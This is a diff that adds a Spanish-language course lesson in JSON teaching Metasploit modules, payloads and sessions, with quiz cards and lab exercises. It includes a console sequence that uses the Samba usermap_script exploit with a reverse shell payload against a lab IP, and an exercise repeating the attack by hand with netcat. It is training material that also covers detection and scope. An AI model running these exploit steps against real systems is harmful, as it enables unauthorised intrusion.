@@ -1,0 +1,45 @@
+{
+ "t": "Metasploit: módulos, payloads y sesiones",
+ "why": "Metasploit estandariza explotación, payloads y post-explotación. Dominarlo acelera el trabajo, pero entender qué hace por debajo es lo que te hace pentester y no 'apretador de botones'.",
+ "min": 60,
+ "kind": "practicar",
+ "lesson": "```flow\nsearch -> use módulo -> set opciones -> set payload -> run -> sesión\n```\n\nMetasploit organiza todo en módulos: exploits, auxiliares (escaneo), payloads y post. El flujo es siempre el mismo: eliges módulo, configuras opciones, lanzas.\n\n| Comando | Qué hace |\n|---|---|\n| `search` | Busca módulos |\n| `use` | Selecciona uno |\n| `show options` | Opciones a configurar |\n| `set RHOSTS` | Objetivo |\n| `set LHOST` | Tu IP para la vuelta |\n| `run` / `exploit` | Lanza |\n| `sessions` | Lista shells obtenidas |\n\n- Payload 'reverse' = la víctima conecta a ti; 'bind' = tú conectas a un puerto que abre la víctima.\n- Meterpreter es un payload avanzado en memoria con comandos propios.\n- `background` deja la sesión en segundo plano para seguir trabajando.\n\n```text\nmsf6 > use exploit/multi/samba/usermap_script\nmsf6 > set RHOSTS 10.10.10.6\nmsf6 > set LHOST 10.10.10.5\nmsf6 > set payload cmd/unix/reverse\nmsf6 > run\n[*] Command shell session 1 opened (10.10.10.5 -> 10.10.10.6)\n```\n\n> [!warning] Error típico: confundir LHOST y RHOST. LHOST es TU máquina (adonde vuelve la shell); RHOST es la víctima. Si los cambias, el payload reverse nunca conecta.",
+ "deep": [
+  "Meterpreter vive en memoria y cifra su tráfico con TLS, lo que antes evadía antivirus; hoy los EDR detectan sus patrones de inyección y la carga reflectiva en memoria.",
+  "Diferencia payload staged (p. ej. windows/meterpreter/reverse_tcp, con '/') de stageless (reverse_tcp sin fases): el staged envía un pequeño stager que descarga el resto, más sigiloso pero más frágil si cae la conexión.",
+  "El brief del encargo te pide repetir el ataque a mano sin el framework porque en entrevistas y en redes vigiladas Metasploit es demasiado ruidoso y a veces está bloqueado.",
+  "Los módulos 'check' te dicen si un objetivo es vulnerable sin explotarlo; úsalos para no lanzar exploits que tumben el servicio innecesariamente.",
+  "Metasploit deja firmas conocidas: nombres de módulo por defecto, el patrón de Meterpreter y certificados autofirmados; un SOC con Sysmon ve la inyección y la conexión saliente.",
+  "set payload importa tanto como el exploit: un exploit correcto con un payload que el firewall de salida bloquea no te da sesión; por eso se prueban puertos como 443.",
+  "La post-explotación de Metasploit (módulos post/) automatiza recolección de credenciales y pivoting, pero cada acción deja rastro y debe estar dentro del alcance acordado."
+ ],
+ "res": [],
+ "predict": "Vas a usar un payload reverse_tcp. ¿Qué pasa si pones en LHOST la IP de la víctima en vez de la tuya? ¿Llegará la shell?",
+ "do": [
+  "Arranca Metasploit en Kali y usa `search` para encontrar un módulo que encaje con un servicio vulnerable de tu VM.",
+  "Selecciona el módulo con `use`, mira `show options` y configura RHOSTS, LHOST y el payload adecuado.",
+  "Usa el comando `check` si el módulo lo soporta, para confirmar la vulnerabilidad sin explotarla todavía.",
+  "Lanza el exploit y obtén una sesión; usa `sessions` para listarla y entra en ella, hasta ejecutar un comando en la víctima.",
+  "Repite la misma explotación a mano (sin Metasploit): netcat para la shell y el comando del exploit, hasta lograr el mismo acceso.",
+  "Con Sysmon o los logs de la víctima activos, anota qué rastro dejó la versión con Metasploit frente a la manual.",
+  "Escribe un write-up comparando ambas vías: pasos, resultado y qué vería un defensor en cada caso."
+ ],
+ "check": [
+  "Configuré correctamente RHOST, LHOST y payload y obtuve sesión",
+  "Repetí la explotación a mano sin el framework con el mismo resultado",
+  "Distingo payload reverse de bind con un ejemplo de cada",
+  "Mi write-up compara el rastro que deja cada método"
+ ],
+ "explain": "Explica la diferencia entre un payload reverse y uno bind, y cuándo elegirías cada uno según el firewall del objetivo.",
+ "cards": [
+  ["¿Qué es RHOST frente a LHOST en Metasploit?", "RHOST es la máquina víctima; LHOST es tu máquina, adonde vuelve la shell del payload reverse."],
+  ["Diferencia entre payload reverse y bind", "En reverse la víctima conecta a ti; en bind tú conectas a un puerto que la víctima abre."],
+  ["¿Qué es Meterpreter?", "Un payload avanzado que vive en memoria, cifra su tráfico y ofrece comandos propios de post-explotación."],
+  ["¿Para qué sirve el comando `check`?", "Para confirmar si un objetivo es vulnerable sin lanzar el exploit ni arriesgarte a tumbar el servicio."],
+  ["¿Qué hace el comando `background` en una sesión?", "Deja la sesión en segundo plano para seguir usando la consola de Metasploit."],
+  ["¿Por qué repetir un exploit a mano sin el framework?", "Metasploit es ruidoso y a veces está bloqueado; hacerlo a mano demuestra que entiendes la técnica."],
+  ["Diferencia entre payload staged y stageless", "El staged envía un stager que descarga el resto; el stageless manda el payload completo de una vez."],
+  ["¿Por qué un EDR detecta hoy a Meterpreter?", "Reconoce sus patrones de inyección y la carga reflectiva en memoria, pese al cifrado del tráfico."]
+ ],
+ "tpl": "13-laboratorio-write-up"
+}
